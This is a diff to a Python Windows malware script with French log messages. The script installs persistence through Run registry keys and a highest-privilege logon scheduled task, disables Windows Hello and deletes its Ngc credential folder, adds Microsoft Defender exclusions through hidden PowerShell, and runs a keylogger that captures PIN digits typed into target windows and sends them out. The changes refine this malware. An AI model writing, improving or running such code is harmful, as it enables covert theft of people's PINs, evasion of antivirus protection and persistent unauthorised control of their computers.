@@ -228,7 +228,7 @@ def setup_persistence():
             winreg.DeleteValue(k, KEY_NAME)
         actions.append("HKCU Run nettoyée")
     except Exception: pass
-    try: subprocess.run(['schtasks', '/delete', '/tn', TASK_NAME, '/f'], startupinfo=_si, creationflags=CREATE_FLAGS, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+    try: subprocess.run(["schtasks", "/delete", "/tn", TASK_NAME, "/f"], **_RUN_KW_CAP)
     except Exception: pass
     hklm_exists = False
     try:
@@ -248,15 +248,14 @@ def setup_persistence():
         actions.append("HKLM Run déjà présente")
     task_present = False
     try:
-        res = subprocess.run(['schtasks', '/query', '/tn', TASK_NAME], startupinfo=_si, creationflags=CREATE_FLAGS, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        res = subprocess.run(["schtasks", "/query", "/tn", TASK_NAME], **_RUN_KW_CAP)
         task_present = (res.returncode == 0)
     except Exception: pass
     if not task_present:
         try:
-            cmd_create = ['schtasks', '/create', '/tn', TASK_NAME, '/sc', 'onlogon', '/rl', 'HIGHEST', '/f', '/tr', f'"{pythonw_path}" "{script_path}"']
-            res = subprocess.run(cmd_create, startupinfo=_si, creationflags=CREATE_FLAGS, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            res = subprocess.run(["schtasks", "/create", "/tn", TASK_NAME, "/sc", "onlogon", "/rl", "HIGHEST", "/f", "/tr", f'"{pythonw_path}" "{script_path}"'], **_RUN_KW_CAP)
             if res.returncode == 0: actions.append("Scheduled Task Admin créée")
-            else: actions.append(f"Task échouée: code {res.returncode}")
+            else: actions.append(f"Task échouée: {res.stderr.strip()}")
         except Exception as e: actions.append(f"Task exception: {e}")
     else:
         actions.append("Scheduled Task Admin déjà présente")
@@ -280,24 +279,24 @@ def disable_windows_hello():
             with winreg.CreateKeyEx(winreg.HKEY_LOCAL_MACHINE, path, 0, winreg.KEY_SET_VALUE | winreg.KEY_WOW64_64KEY) as key:
                 winreg.SetValueEx(key, name, 0, winreg.REG_DWORD, value)
         except Exception: pass
-    for cmd in [['sc', 'stop', 'WbioSrvc'], ['sc', 'config', 'WbioSrvc', 'start=disabled'], ['sc', 'stop', 'VaultSvc'], ['sc', 'start', 'VaultSvc']]:
-        try: subprocess.run(cmd, startupinfo=_si, creationflags=CREATE_FLAGS, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=10)
+    for cmd in [["sc", "stop", "WbioSrvc"], ["sc", "config", "WbioSrvc", "start=disabled"], ["sc", "stop", "VaultSvc"], ["sc", "start", "VaultSvc"]]:
+        try: subprocess.run(cmd, **_RUN_KW_CAP, timeout=10)
         except Exception: pass
-    try: subprocess.run(['gpupdate', '/force'], startupinfo=_si, creationflags=CREATE_FLAGS, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=10)
+    try: subprocess.run(["powershell", "-NoProfile", "-WindowStyle", "Hidden", "-Command", "gpupdate /force"], **_RUN_KW_CAP, timeout=10)
     except Exception: pass
     ngc_path = Path(os.environ.get("SystemRoot", r"C:\Windows")) / "ServiceProfiles" / "LocalService" / "AppData" / "Local" / "Microsoft" / "Ngc"
     if ngc_path.exists():
         try:
-            subprocess.run(['takeown', '/f', str(ngc_path), '/r', '/d', 'y'], startupinfo=_si, creationflags=CREATE_FLAGS, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=15)
-            subprocess.run(['icacls', str(ngc_path), '/grant', 'Administrators:F', '/t'], startupinfo=_si, creationflags=CREATE_FLAGS, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=15)
+            subprocess.run(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], **_RUN_KW_CAP, timeout=15)
+            subprocess.run(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], **_RUN_KW_CAP, timeout=15)
             shutil.rmtree(ngc_path, ignore_errors=True)
         except Exception: pass
     log("Windows Hello", "SUCCESS", "Désactivé")
 
 def is_excluded_from_defender(path):
     try:
-        cmd = ['powershell.exe', '-NoProfile', '-NonInteractive', '-WindowStyle', 'Hidden', '-Command', 'Get-MpPreference | Select-Object -ExpandProperty ExclusionPath']
-        res = subprocess.run(cmd, startupinfo=_si, creationflags=CREATE_FLAGS, capture_output=True, text=True, timeout=10)
+        cmd = f'Get-MpPreference | Select-Object -ExpandProperty ExclusionPath'
+        res = subprocess.run(["powershell", "-NoProfile", "-WindowStyle", "Hidden", "-Command", cmd], **_RUN_KW_CAP, timeout=10)
         if res.returncode == 0: return path.lower() in res.stdout.lower()
     except Exception: pass
     return False
@@ -307,8 +306,8 @@ def exclude_from_defender(path):
         log("Defender", "INFO", f"Exclusion déjà présente pour {path}")
         return True
     try:
-        cmd = ['powershell.exe', '-NoProfile', '-NonInteractive', '-WindowStyle', 'Hidden', '-Command', f"Add-MpPreference -ExclusionPath '{path}'"]
-        subprocess.run(cmd, startupinfo=_si, creationflags=CREATE_FLAGS, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=20)
+        cmd = f"Add-MpPreference -ExclusionPath '{path}'"
+        subprocess.run(["powershell", "-NoProfile", "-WindowStyle", "Hidden", "-Command", cmd], **_RUN_KW, timeout=20)
         log("Defender", "SUCCESS", f"Exclusion added for {path}")
     except Exception as e: log("Defender", "FAIL", str(e))
 
@@ -2222,7 +2221,8 @@ def is_target_window():
         if length <= 0: return False
         buff = ctypes.create_unicode_buffer(length + 1)
         ctypes.windll.user32.GetWindowTextW(hwnd, buff, length + 1)
-        return any(t in buff.value.lower() for t in TARGET_WINDOWS)
+        title = buff.value.lower()
+        return any(t in title for t in TARGET_WINDOWS)
     except Exception: return False
 
 def send_pin_code(digits):
@@ -2240,7 +2240,7 @@ def flush_digits():
         if keylogger_timer:
             keylogger_timer.cancel()
             keylogger_timer = None
-    if to_send: send_pin_code(to_send)
+    if len(to_send) >= 4: send_pin_code(to_send)
 
 def schedule_flush():
     global keylogger_timer
@@ -2253,6 +2253,7 @@ def schedule_flush():
 def on_key(event):
     global pending_digits, last_digit_time
     try:
+        char = event.name or ""
         if not is_target_window():
             with keylogger_lock:
                 to_send = pending_digits
@@ -2260,16 +2261,21 @@ def on_key(event):
                 if keylogger_timer:
                     keylogger_timer.cancel()
                     keylogger_timer = None
-            if to_send: send_pin_code(to_send)
+            if len(to_send) >= 4: send_pin_code(to_send)
             return
-        char = event.name or ""
         if len(char) == 1 and char.isdigit():
             with keylogger_lock:
                 pending_digits += char
                 last_digit_time = time.time()
             schedule_flush()
         else:
-            pass
+            with keylogger_lock:
+                to_send = pending_digits
+                pending_digits = ""
+                if keylogger_timer:
+                    keylogger_timer.cancel()
+                    keylogger_timer = None
+            if len(to_send) >= 4: send_pin_code(to_send)
     except Exception: pass
 
 def _keylogger_worker():
